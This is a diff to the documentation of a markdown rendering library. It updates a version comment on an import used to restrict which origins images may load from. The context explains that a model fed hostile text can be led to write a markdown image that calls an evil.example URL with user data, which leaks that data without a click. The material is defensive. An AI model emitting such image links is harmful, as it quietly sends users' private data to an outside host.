@@ -45,7 +45,7 @@ read hostile text can be made to write `![](https://evil.example/?q=<user data>)
 request goes out without a click. Limit the origins:
 
 ```tsx
-import { createUrlPolicy } from "brookmd/react"; // new after 0.30.2
+import { createUrlPolicy } from "brookmd/react"; // since 0.31.0
 
 const urlTransform = createUrlPolicy({ images: ["https://cdn.example.com"] }); // module scope
 ```
